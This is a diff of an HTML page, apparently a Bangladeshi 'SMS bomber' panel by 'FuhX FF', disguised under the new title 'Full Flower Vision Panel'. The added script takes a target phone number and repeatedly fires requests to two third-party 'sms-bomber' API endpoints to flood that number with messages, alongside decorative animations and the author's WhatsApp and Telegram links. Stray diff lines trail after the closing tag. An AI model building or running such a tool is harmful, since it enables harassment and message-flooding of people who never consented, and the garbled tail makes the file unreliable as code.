@@ -3,7 +3,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>FuhX FF SMS BOMBER ZONE</title>
+<title>Full Flower Vision Panel</title>
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <style>
 *{box-sizing:border-box;margin:0;padding:0;}
@@ -11,11 +11,11 @@ body{font-family:Arial,sans-serif;color:#fff;overflow:hidden;background:#0b0013;
 canvas#bg{position:fixed;top:0;left:0;width:100%;height:100%;z-index:-1;}
 
 /* Panel */
-.panel{max-width:650px;margin:40px auto;padding:25px;background:rgba(0,0,0,0.55);border-radius:25px;box-shadow:0 0 60px #ff2a8a;text-align:center;backdrop-filter:blur(8px);}
+.panel{max-width:550px;margin:40px auto;padding:25px;background:rgba(0,0,0,0.55);border-radius:25px;box-shadow:0 0 60px #ff2a8a;text-align:center;backdrop-filter:blur(8px);}
 
 /* Admin */
 .admin{display:flex;align-items:flex-start;gap:16px;margin-bottom:16px;cursor:pointer;}
-.admin img{width:0px;height:0px;border-radius:0%;border:3px solid #ff4da6;box-shadow:0 0 18px #ff2a8a;transition:0.3s;}
+.admin img{width:90px;height:90px;border-radius:50%;border:3px solid #ff4da6;box-shadow:0 0 18px #ff2a8a;transition:0.3s;}
 .admin .info{font-size:14px;line-height:1.4;max-width:300px;}
 .admin .name{font-weight:bold;font-size:18px;color:#7CFFB2;}
 .admin .role{color:#ffd1e8;margin-top:2px;font-size:14px;}
@@ -71,7 +71,7 @@ button.stop{background:linear-gradient(45deg,#555,#999);}
 
   <!-- Admin -->
   <div class="admin" id="admin">
-    <img src="https://drive.usercontent.google.com/u/0/uc?id=1HIFJQZ_xwA3UgsRoJsSNTxDvpVONniis&export=download" 
+    <img src="https://seostudio.tools/dl.php?token=+ixZ6aLy08arfdsQfaMQ81e5KRg09ec9hhjPznNfVxo8KVt1a1sH+tQEVU9HpfT3VW7Zyqy5is1yPSyZ5CQUpbkEvuXR8N0HcoZXT6kUQncgvatmDkDuaA0SbWBufAJqbuJyG72uXW8JzKrwwYQ7cKvkekVR7bSyGKXebkXqr9qEIdCUmetuFISAd0bjqoBq3OkvxXqlkmxmZQHvq/PUsYhJkCauysio" 
          onerror="this.src=''">
     <div class="info">
       <div class="name">Fuhx FF</div>
@@ -85,6 +85,254 @@ button.stop{background:linear-gradient(45deg,#555,#999);}
       <div class="links" style="margin-top:6px;">
         <a href="https://wa.me/8801924225097" target="_blank">
           <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg">
+        </a>
+        <a href="https://t.me/@Fuhxff" target="_blank">
+          <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg">
+        </a>
+      </div>
+    </div>
+  </div>
+
+  <!-- Welcome -->
+  <div id="welcome"></div>
+
+  <!-- Inputs -->
+  <input id="number" placeholder="target number ">
+  <input id="count" type="number" min="1" max="12" value="1">
+  <label style="display:block;margin-top:8px">
+    <input type="checkbox" id="msgToggle" checked> Message System ON
+  </label>
+
+  <!-- Target -->
+  <div class="targetBox">
+  <div>TARGET NUMBER</div>
+  <div class="number" id="targetNum">— — —</div>
+
+  <!-- SMS COUNTER এখানে -->
+  <div id="counter" style="
+    margin-top:8px;
+    font-size:15px;
+    color:#ffd1e8;
+    text-shadow:0 0 8px #ff2a8a;
+  ">
+    Sent: 0 / 0
+  </div>
+</div>
+
+  <!-- Buttons -->
+  <button onclick="startSend()">▶ START</button>
+  <button class="stop" onclick="stopSend()">⏹ STOP</button>
+
+  <!-- Status -->
+  <div class="timeBox">
+    <div id="liveTime">🕒 Loading...</div>
+    <div id="visitCount">👁️ Total Visits: 0</div>
+    <div id="lifetime">⏳ Lifetime: 00d 00h 00m 00s</div>
+  </div>
+
+  <!-- Video -->
+  <div style="position:relative;padding-bottom:56.25%;height:0;overflow:hidden;">
+  <iframe src="https://streamable.com/e/eysfty" 
+          style="position:absolute;top:0;left:0;width:100%;height:100%;" 
+          frameborder="0" allowfullscreen></iframe>
+</div>
+
+  <div id="counter">Sent: 0 / 0</div>
+  <div id="status">Ready</div>
+
+</div>
+
+<script>
+// Background particles
+const c = bg, ctx = c.getContext("2d");
+function resize(){c.width=innerWidth;c.height=innerHeight;}
+window.onresize=resize; resize();
+
+let particles = [...Array(300)].map(()=>({
+  x:Math.random()*c.width,
+  y:Math.random()*c.height,
+  r:Math.random()*2+1,
+  vx:(Math.random()-0.5)*1.5,
+  vy:(Math.random()-0.5)*1.5
+}));
+
+c.addEventListener('click', e=>{
+  for(let i=0;i<30;i++){
+    particles.push({
+      x:e.clientX,
+      y:e.clientY,
+      r:Math.random()*3+1,
+      vx:(Math.random()-0.5)*3,
+      vy:(Math.random()-0.5)*3
+    });
+  }
+});
+
+function draw(){
+  ctx.fillStyle="rgba(11,0,19,0.3)";
+  ctx.fillRect(0,0,c.width,c.height);
+
+  particles.forEach(p=>{
+    p.x += p.vx;
+    p.y += p.vy;
+    if(p.x<0||p.x>c.width)p.vx*=-1;
+    if(p.y<0||p.y>c.height)p.vy*=-1;
+    ctx.beginPath();
+    ctx.arc(p.x,p.y,p.r,0,Math.PI*2);
+    ctx.fillStyle="rgba(255,42,138,0.8)";
+    ctx.shadowBlur=8;
+    ctx.shadowColor="#ff2a8a";
+    ctx.fill();
+  });
+  requestAnimationFrame(draw);
+}
+draw();
+
+// Floating emojis
+setInterval(()=>{
+  const e=document.createElement("div"); e.className="emoji";
+  e.innerText=["✨","👽","🌚","🔥","🔥","🗿"][Math.floor(Math.random()*6)];
+  e.style.left=Math.random()*100+"vw"; e.style.animationDuration=(3+Math.random()*3)+"s";
+  document.body.appendChild(e); setTimeout(()=>e.remove(),6000);
+},600);
+
+// Floating sparkles
+setInterval(()=>{
+  const s=document.createElement("div"); s.className="sparkle";
+  s.innerText=["✦","✧","★","✶"][Math.floor(Math.random()*5)];
+  s.style.left=Math.random()*110+"vw";
+  s.style.bottom="-45px";
+  s.style.animationDuration=(4+Math.random()*4)+"s";
+  document.body.appendChild(s);
+  setTimeout(()=>s.remove(),400000);
+},40000);
+
+// Welcome typing
+const welcome = document.getElementById('welcome');
+const msg = "WELCOME FuhX FF HACKING ZONE🗿";
+let i = 0;
+function typeWelcome(){
+  if(i<msg.length){
+    const span = document.createElement('span');
+    span.innerText = msg[i];
+    span.style.color = `hsl(${i*25%360},100%,70%)`;
+    welcome.appendChild(span);
+    i++; setTimeout(typeWelcome,80);
+  } else {setTimeout(()=>{welcome.innerHTML="";i=0;typeWelcome();},1500);}
+}
+typeWelcome();
+
+// Live Time & Date
+function updateLiveTime(){
+  const now = new Date();
+  const date = now.toLocaleDateString('en-GB', {day:'2-digit', month:'short', year:'numeric'});
+  const time = now.toLocaleTimeString('en-US', {hour:'2-digit',minute:'2-digit',second:'2-digit'});
+  document.getElementById("liveTime").innerHTML = `🕒 <b>Live:</b> ${date} | ${time}`;
+}
+setInterval(updateLiveTime,1000);
+updateLiveTime();
+
+// Visit Counter
+let visits = localStorage.getItem("full_flower_visits");
+visits = visits ? parseInt(visits)+1 : 1;
+localStorage.setItem("full_flower_visits", visits);
+document.getElementById("visitCount").innerHTML = `👁️ <b>Total Visits:</b> ${visits}`;
+
+// Lifetime Timer (example: 7 days from first visit)
+let startTime = localStorage.getItem("full_flower_lifetime");
+if(!startTime){startTime = Date.now(); localStorage.setItem("full_flower_lifetime", startTime);}
+function updateLifetime(){
+  const end = parseInt(startTime)+7*24*60*60*1000;
+  let diff = end - Date.now();
+  if(diff<0) diff=0;
+  const d=Math.floor(diff/86400000);
+  const h=Math.floor(diff%86400000/3600000);
+  const m=Math.floor(diff%3600000/60000);
+  const s=Math.floor(diff%60000/1000);
+  document.getElementById("lifetime").innerHTML=`⏳ Lifetime: ${d}d ${h}h ${m}m ${s}s`;
+}
+setInterval(updateLifetime,1000);
+updateLifetime();
+
+// ===== Multi API SMS =====
+const APIS=[
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://ultranetrn.com.br/fonts/api.php?number=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`,
+    n=>`https://mahbub-ullash.cyberbot.top/api/sms-bomber?api_key=hello_world&phone=${encodeURIComponent(n)}`
+];
+let timer=null,running=false,sent=0,maxSend=0;
+
+function startSend(){
+    const num = document.getElementById('number').value.trim();
+    const countVal = document.getElementById('count').value;
+    const status = document.getElementById('status');
+    const counter = document.getElementById('counter');
+    const targetNum = document.getElementById('targetNum');
+
+    if(!/^01\d{9}$/.test(num)){
+        status.innerText="❌ Invalid number"; return;
+    }
+    if(!document.getElementById('msgToggle').checked){
+        status.innerText="🚫 Message system OFF"; return;
+    }
+
+    const bgm = document.getElementById('bgm');
+    bgm.play().catch(()=>{console.log("Autoplay blocked")});
+
+    const times = Math.min(12, parseInt(countVal)||1);
+    sent=0; maxSend=times*APIS.length;
+    targetNum.innerText=num;
+    counter.innerText=`Sent: 0 / ${maxSend}`;
+    status.innerText="Running…"; running=true;
+
+    function hit(){
+        if(!running) return;
+        if(sent>=maxSend){status.innerText="✅ Completed"; running=false; return;}
+        const api = APIS[sent % APIS.length];
+        const img = new Image();
+        img.src = api(num)+"&t="+Date.now();
+        sent++; counter.innerText=`Sent: ${sent} / ${maxSend}`;
+        if(running) timer=setTimeout(hit,300);
+    }
+    hit();
+}
+
+function stopSend(){
+    running=false;
+    if(timer){clearTimeout(timer);timer=null;}
+    document.getElementById('status').innerText="⏹ Stopped";
+}
+</script>
+</body>
+</html>
         </a>
         <a href="https://t.me/@Fuhxff" target="_blank">
           <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg">
